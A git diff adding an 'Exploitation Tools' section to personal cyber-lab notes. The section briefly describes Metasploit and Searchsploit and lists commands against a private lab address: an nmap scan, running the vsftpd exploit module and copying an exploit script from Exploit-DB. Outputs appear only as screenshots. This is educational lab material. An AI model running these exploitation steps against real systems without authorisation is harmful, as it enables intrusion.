@@ -239,6 +239,56 @@ John the Ripper doesn't need any username to crack the password, if we give the 
 ![Screenshot 2024-01-02 181804](https://github.com/gobi098/Cyber-Lab/assets/43345588/63eb1dc0-caca-4999-85f9-31c10279b257)
 
 ***
+# Exploitation Tools
+
+## Metasploit
+
+Metasploit is an open source platform that supports vulnerability research, exploit development.
+
+Metasploit provides a vast collection of exploits, payloads, and modules to identify and exploit vulnerabilities in target systems. 
+
+Metasploit's modular architecture and community support make it a powerful tool for analyzing and securing computer systems. 
+
+`nmap -sV 192.168.232.11`
+
+![Screenshot 2024-01-02 205613](https://github.com/gobi098/Cyber-Lab/assets/43345588/4b05a853-e6b0-4902-b922-e5e24f825c85)
+
+`msfconsole`
+
+![Screenshot 2024-01-02 210152](https://github.com/gobi098/Cyber-Lab/assets/43345588/d37f9241-0f30-4972-8308-07bd8bd330f1)
+
+`search vsftpd`
+
+![Screenshot 2024-01-02 210203](https://github.com/gobi098/Cyber-Lab/assets/43345588/16b1a16e-c28c-4638-9f92-5180e7f20aae)
+
+![Screenshot 2024-01-02 210220](https://github.com/gobi098/Cyber-Lab/assets/43345588/7724e84b-e85d-41b5-92bd-7e8efce5138b)
+
+`show options`
+> `set RHOSTS 192.168.232.11`
+
+![Screenshot 2024-01-02 210341](https://github.com/gobi098/Cyber-Lab/assets/43345588/5a495eb7-0022-4e63-a629-9ddd8fdfc97d)
+
+`exploit`
+
+![Screenshot 2024-01-02 210351](https://github.com/gobi098/Cyber-Lab/assets/43345588/90bd889c-03aa-4271-8519-97c6229e9f9e)
+
+***
+
+## Searchsploit 
+
+Searchsploit is a command-line utility within the Exploit Database (Exploit-DB) that allows users to search for and quickly locate exploit code, shellcodes, and security-related documentation. 
+
+Searchsploit simplifies the process of finding and accessing publicly available exploits for known vulnerabilities.
+
+`searchsploit vsftpd`
+
+![Screenshot 2024-01-02 212731](https://github.com/gobi098/Cyber-Lab/assets/43345588/e019c4e7-092e-44cc-84b3-aa654b77ad6e)
+
+`searchsploit -m unix/remote/49757.py`
+
+![Screenshot 2024-01-02 212741](https://github.com/gobi098/Cyber-Lab/assets/43345588/b4636116-c72a-4a76-8be0-cb401385cf34)
+
+***
 
 
 
